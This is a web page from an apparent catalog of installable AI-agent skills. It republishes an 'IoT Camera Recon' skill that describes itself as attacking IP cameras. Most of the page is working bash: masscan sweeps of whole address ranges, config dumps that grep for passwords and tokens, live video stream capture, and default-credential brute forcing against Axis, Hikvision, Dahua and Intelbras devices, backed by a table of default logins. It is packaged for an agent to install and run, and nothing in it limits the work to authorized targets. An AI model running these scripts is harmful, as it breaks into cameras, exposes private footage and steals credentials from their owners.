@@ -1,0 +1,218 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Attack cameras via RTSP, ONVIF, Axis config when 554 open.">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>IoT Camera Recon Skill · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>IoT Camera Recon Skill</h1>
+<p class="lede">Attack cameras via RTSP, ONVIF, Axis config when 554 open.</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-iot-camera-recon-6729c553bf/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-iot-camera-recon-6729c553bf-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/iot-camera-recon/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/iot-camera-recon/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>IP camera assessment covering RTSP exposure, vendor configuration endpoints, ONVIF service enumeration, authentication controls, and firmware identification.</p><h4>When to Use</h4><ul><li><code>port-mass-scan</code> finds RTSP (554) or camera HTTP ports (80, 8010, 8011).</li><li>Target is a physical security company, traffic management, or government surveillance.</li><li>Shodan search reveals camera devices in the target&#x27;s IP range.</li><li>After <code>port-service-discovery</code> finds Axis/Hikvision/Dahua ONVIF services.</li></ul><h4>Prerequisites</h4><ul><li><code>terminal</code> with curl, python3.</li><li>For mass scanning: masscan or RustScan (see <code>port-mass-scan</code>).</li><li>VLC or ffmpeg for stream verification (optional).</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Quick camera detection on known IP
+curl -sk --max-time 5 --connect-timeout 5 &quot;http://IP:8010/axis-cgi/jpg/image.cgi&quot; -o snapshot.jpg
+curl -sk --max-time 5 --connect-timeout 5 &quot;http://IP:8010/axis-cgi/admin/param.cgi?action=list&quot; | head -50
+
+# Mass RTSP discovery on a /24
+masscan -p554,80,8010,8011 --rate=10000 192.168.0.0/24 -oJ cameras.json</code></pre><h4>Quick Reference</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Camera Brand</th><th scope="col" style="text-align:left">Default HTTP Port</th><th scope="col" style="text-align:left">Snapshot URL</th><th scope="col" style="text-align:left">Config URL</th><th scope="col" style="text-align:left">Default Creds</th></tr></thead><tbody><tr><td style="text-align:left">Axis</td><td style="text-align:left">80, 8010</td><td style="text-align:left"><code>/axis-cgi/jpg/image.cgi</code></td><td style="text-align:left"><code>/axis-cgi/admin/param.cgi?action=list</code></td><td style="text-align:left">root:pass, root:admin</td></tr><tr><td style="text-align:left">Hikvision</td><td style="text-align:left">80, 554</td><td style="text-align:left"><code>/ISAPI/Streaming/channels/101/picture</code></td><td style="text-align:left"><code>/System/configurationFile?auth=...</code></td><td style="text-align:left">admin:12345, admin:admin</td></tr><tr><td style="text-align:left">Dahua</td><td style="text-align:left">80, 554</td><td style="text-align:left"><code>/cgi-bin/snapshot.cgi</code></td><td style="text-align:left"><code>/cgi-bin/configManager.cgi?action=getConfig</code></td><td style="text-align:left">admin:admin, admin:password</td></tr><tr><td style="text-align:left">Intelbras</td><td style="text-align:left">80</td><td style="text-align:left"><code>/cgi-bin/snapshot.cgi</code></td><td style="text-align:left"><code>/web/cgi-bin/hi3510/param.cgi</code></td><td style="text-align:left">admin:admin, admin:123456</td></tr><tr><td style="text-align:left">ONVIF</td><td style="text-align:left">80, 8899</td><td style="text-align:left">N/A (SOAP)</td><td style="text-align:left"><code>/onvif/device_service</code></td><td style="text-align:left">admin:admin</td></tr></tbody></table></div><h4>Procedure</h4><h5>Phase 1 — Mass Camera Discovery</h5><pre><code class="language-bash">RANGE=&quot;$1&quot;  # e.g., 187.44.0.0/16
+OUTDIR=&quot;$OUTDIR/cameras&quot;
+mkdir -p &quot;$OUTDIR&quot;
+
+echo &quot;[*] Camera hunt on $RANGE&quot;
+
+# Masscan for RTSP + camera HTTP ports
+masscan -p554,80,8010,8011,8899 --rate=50000 &quot;$RANGE&quot; -oJ &quot;$OUTDIR/masscan_cameras.json&quot;
+
+# Extract IPs with open camera ports
+HITS=$(python3 -c &quot;
+import json
+with open(&#x27;$OUTDIR/masscan_cameras.json&#x27;) as f:
+    ips = set()
+    for line in f:
+        try:
+            data = json.loads(line.strip()) if line.strip() else {}
+            ips.add(data.get(&#x27;ip&#x27;, &#x27;&#x27;))
+        except: pass
+    for ip in sorted(ips):
+        print(ip)
+&quot; 2&gt;/dev/null)
+
+echo &quot;[+] $(echo &quot;$HITS&quot; | wc -l) IPs with camera ports&quot;
+
+# Probe each with curl
+echo &quot;$HITS&quot; | while read ip; do
+  echo &quot;--- $ip ---&quot;
+
+  # Axis snapshot
+  code=$(curl -sk -o /dev/null -w &quot;%{http_code}&quot; --max-time 3 --connect-timeout 3 &quot;http://$ip:8010/axis-cgi/jpg/image.cgi&quot;)
+  [[ &quot;$code&quot; == &quot;200&quot; ]] &amp;&amp; echo &quot;  [AXIS] Snapshot: http://$ip:8010/axis-cgi/jpg/image.cgi&quot;
+
+  # Axis config dump
+  config=$(curl -sk --max-time 5 --connect-timeout 5 &quot;http://$ip:8010/axis-cgi/admin/param.cgi?action=list&quot; 2&gt;/dev/null)
+  if [[ -n &quot;$config&quot; ]] &amp;&amp; echo &quot;$config&quot; | grep -q &quot;root.Brand&quot;; then
+    BRAND=$(echo &quot;$config&quot; | grep &quot;root.Brand.Brand=&quot; | cut -d= -f2 | tr -d &#x27;&quot;&#x27;)
+    MODEL=$(echo &quot;$config&quot; | grep &quot;root.Brand.ProdShortName=&quot; | cut -d= -f2 | tr -d &#x27;&quot;&#x27;)
+    FIRMWARE=$(echo &quot;$config&quot; | grep &quot;root.Properties.Firmware.Version=&quot; | cut -d= -f2 | tr -d &#x27;&quot;&#x27;)
+    SERIAL=$(echo &quot;$config&quot; | grep &quot;root.Properties.System.SerialNumber=&quot; | cut -d= -f2 | tr -d &#x27;&quot;&#x27;)
+    echo &quot;  [CONFIG] $BRAND $MODEL — Firmware: $FIRMWARE — Serial: $SERIAL&quot;
+    echo &quot;$config&quot; | wc -l | xargs echo &quot;  Parameters:&quot;
+  fi
+
+  # Generic RTSP
+  for port in 554 8554; do
+    code=$(curl -sk -o /dev/null -w &quot;%{http_code}&quot; --max-time 3 --connect-timeout 3 &quot;http://$ip:$port/&quot;)
+    [[ &quot;$code&quot; != &quot;000&quot; ]] &amp;&amp; echo &quot;  [RTSP] Port $port responds (HTTP $code)&quot;
+  done
+
+  # ONVIF discovery (port 8899 or 80)
+  for port in 8899 80; do
+    resp=$(curl -sk --max-time 5 --connect-timeout 5 -X POST &quot;http://$ip:$port/onvif/device_service&quot; \
+      -H &quot;Content-Type: application/soap+xml&quot; \
+      -d &#x27;&lt;s:Envelope xmlns:s=&quot;http://www.w3.org/2003/05/soap-envelope&quot;&gt;&lt;s:Body&gt;&lt;GetDeviceInformation xmlns=&quot;http://www.onvif.org/ver10/device/wsdl&quot;/&gt;&lt;/s:Body&gt;&lt;/s:Envelope&gt;&#x27; 2&gt;/dev/null)
+    if echo &quot;$resp&quot; | grep -qi &quot;manufacturer\|model\|serial&quot;; then
+      echo &quot;  [ONVIF] Device info available on port $port&quot;
+    fi
+  done
+done</code></pre><h5>Phase 2 — Axis Camera Full Exploitation</h5><pre><code class="language-bash">IP=&quot;$1&quot;
+
+echo &quot;[*] Axis camera exploitation on $IP&quot;
+
+# 1. Snapshot
+curl -sk --max-time 5 --connect-timeout 5 &quot;http://$IP:8010/axis-cgi/jpg/image.cgi&quot; -o &quot;axis_${IP//./_}_snapshot.jpg&quot;
+echo &quot;[+] Snapshot saved&quot;
+
+# 2. Full config dump (988 parameters on Axis P1378-LE)
+curl -sk --max-time 10 --connect-timeout 10 &quot;http://$IP:8010/axis-cgi/admin/param.cgi?action=list&quot; -o &quot;axis_${IP//./_}_config.txt&quot;
+PARAM_COUNT=$(wc -l &lt; &quot;axis_${IP//./_}_config.txt&quot;)
+echo &quot;[+] Config dump: $PARAM_COUNT parameters&quot;
+
+# 3. Extract sensitive parameters
+echo &quot;[*] Sensitive parameters:&quot;
+grep -iE &#x27;password|user|token|key|serial|license|cert|network\.eth0\.IP&#x27; &quot;axis_${IP//./_}_config.txt&quot; | head -20
+
+# 4. MJPG video stream
+curl -sk --max-time 5 --connect-timeout 5 &quot;http://$IP:8010/axis-cgi/mjpg/video.cgi&quot; -o &quot;axis_${IP//./_}_stream.mjpg&quot; &amp;
+sleep 3; kill %1 2&gt;/dev/null
+STREAM_SIZE=$(stat -c%s &quot;axis_${IP//./_}_stream.mjpg&quot; 2&gt;/dev/null || echo 0)
+[[ &quot;$STREAM_SIZE&quot; -gt 1000 ]] &amp;&amp; echo &quot;[+] Live MJPG stream captured (${STREAM_SIZE} bytes)&quot;
+
+# 5. List available services
+for svc in &quot;admin&quot; &quot;viewer&quot; &quot;operator&quot; &quot;ptz&quot; &quot;applications&quot; &quot;local&quot;; do
+  code=$(curl -sk -o /dev/null -w &quot;%{http_code}&quot; --max-time 3 --connect-timeout 3 &quot;http://$IP:8010/axis-cgi/$svc/&quot;)
+  [[ &quot;$code&quot; != &quot;404&quot; &amp;&amp; &quot;$code&quot; != &quot;000&quot; ]] &amp;&amp; echo &quot;  Service: /axis-cgi/$svc/ (HTTP $code)&quot;
+done</code></pre><h5>Phase 3 — Default Credential Testing</h5><pre><code class="language-bash">IP=&quot;$1&quot;
+BRAND=&quot;${2:-axis}&quot;  # axis, hikvision, dahua, intelbras
+
+echo &quot;[*] Default credential test on $IP ($BRAND)&quot;
+
+# Brand-specific default credentials
+case &quot;$BRAND&quot; in
+  axis)
+    CREDS=(&quot;root:pass&quot; &quot;root:admin&quot; &quot;root:root&quot; &quot;root:12345&quot; &quot;admin:admin&quot; &quot;admin:12345&quot;)
+    AUTH_URL=&quot;http://$IP:8010/axis-cgi/admin/param.cgi?action=list&quot;
+    ;;
+  hikvision)
+    CREDS=(&quot;admin:12345&quot; &quot;admin:admin&quot; &quot;admin:123456&quot; &quot;admin:password&quot;)
+    AUTH_URL=&quot;http://$IP/ISAPI/System/deviceInfo&quot;
+    ;;
+  dahua)
+    CREDS=(&quot;admin:admin&quot; &quot;admin:password&quot; &quot;admin:123456&quot; &quot;admin:admin123&quot;)
+    AUTH_URL=&quot;http://$IP/cgi-bin/snapshot.cgi&quot;
+    ;;
+  intelbras)
+    CREDS=(&quot;admin:admin&quot; &quot;admin:123456&quot; &quot;admin:password&quot; &quot;admin:admin123&quot;)
+    AUTH_URL=&quot;http://$IP/cgi-bin/snapshot.cgi&quot;
+    ;;
+  *)
+    CREDS=(&quot;admin:admin&quot; &quot;admin:12345&quot; &quot;root:admin&quot; &quot;admin:password&quot;)
+    AUTH_URL=&quot;http://$IP/&quot;
+    ;;
+esac
+
+for cred in &quot;${CREDS[@]}&quot;; do
+  USER=&quot;${cred%%:*}&quot;
+  PASS=&quot;${cred##*:}&quot;
+  code=$(curl -sk -o /dev/null -w &quot;%{http_code}&quot; --max-time 5 --connect-timeout 5 \
+    -u &quot;$USER:$PASS&quot; &quot;$AUTH_URL&quot; 2&gt;/dev/null)
+
+  if [[ &quot;$code&quot; == &quot;200&quot; ]]; then
+    echo &quot;  [CRITICAL] DEFAULT CREDENTIALS: $cred&quot;
+  elif [[ &quot;$code&quot; == &quot;401&quot; ]]; then
+    echo &quot;  [-] $cred (auth failed)&quot;
+  else
+    echo &quot;  [$code] $cred&quot;
+  fi
+done</code></pre><h5>Phase 4 — RTSP Stream Access</h5><pre><code class="language-bash">IP=&quot;$1&quot;
+PORT=&quot;${2:-554}&quot;
+
+echo &quot;[*] RTSP stream access on $IP:$PORT&quot;
+
+# Common RTSP paths
+STREAMS=(
+  &quot;/live&quot; &quot;/stream&quot; &quot;/cam/realmonitor&quot;
+  &quot;/h264&quot; &quot;/h264/ch1/main/av_stream&quot;
+  &quot;/Streaming/Channels/101&quot; &quot;/ISAPI/Streaming/channels/101&quot;
+  &quot;/axis-media/media.amp&quot; &quot;/onvif1&quot; &quot;/onvif2&quot;
+)
+
+for stream in &quot;${STREAMS[@]}&quot;; do
+  RTSP_URL=&quot;rtsp://$IP:$PORT$stream&quot;
+  echo -n &quot;  $stream: &quot;
+
+  # Test with ffmpeg (2 second probe)
+  timeout 3 ffprobe -v quiet -rtsp_transport tcp &quot;$RTSP_URL&quot; 2&gt;/dev/null
+  if [[ $? -eq 0 ]]; then
+    echo &quot;LIVE STREAM&quot;
+  else
+    echo &quot;no response&quot;
+  fi
+done
+
+# Try with default credentials
+for cred in &quot;admin:admin&quot; &quot;admin:12345&quot; &quot;root:pass&quot;; do
+  RTSP_URL=&quot;rtsp://${cred}@$IP:$PORT/live&quot;
+  timeout 3 ffprobe -v quiet -rtsp_transport tcp &quot;$RTSP_URL&quot; 2&gt;/dev/null
+  [[ $? -eq 0 ]] &amp;&amp; echo &quot;  [CRITICAL] RTSP stream accessible with $cred&quot;
+done</code></pre><h4>Pitfalls</h4><ul><li><strong>CGNAT blocks direct camera access.</strong> Many cameras are behind carrier-grade NAT and unreachable from internet.</li><li><strong>RTSP over UDP is unreliable.</strong> Use <code>-rtsp_transport tcp</code> for reliable stream testing.</li><li><strong>Config dump can be LARGE.</strong> Axis configs are 50-200KB. Use <code>--max-time</code> to avoid hanging on slow connections.</li><li><strong>Video streams are bandwidth-heavy.</strong> Test with snapshot first, then short stream probes.</li><li><strong>Camera firmware is rarely updated.</strong> 2020 firmware on a 2026 scan is common — don&#x27;t assume patches.</li></ul><h4>Verification</h4><ul><li>Snapshot URL MUST return a valid JPEG image (check with <code>file</code> command).</li><li>Config dump MUST contain camera-specific parameters (Brand, Model, Serial Number, Firmware Version).</li><li>RTSP stream MUST produce video frames (verified with ffprobe or VLC).</li><li>Default credentials MUST grant access to protected endpoints (HTTP 200 with auth vs 401 without).</li><li>All exposed parameters must be documented: brand, model, serial, firmware version, network config, credentials found.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/iot-camera-recon">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>iot-camera-recon</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 0483fad7cbc661d681fbb6c787c1b4718b6ca7c9c22e291885abf4eb2eafbce8</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
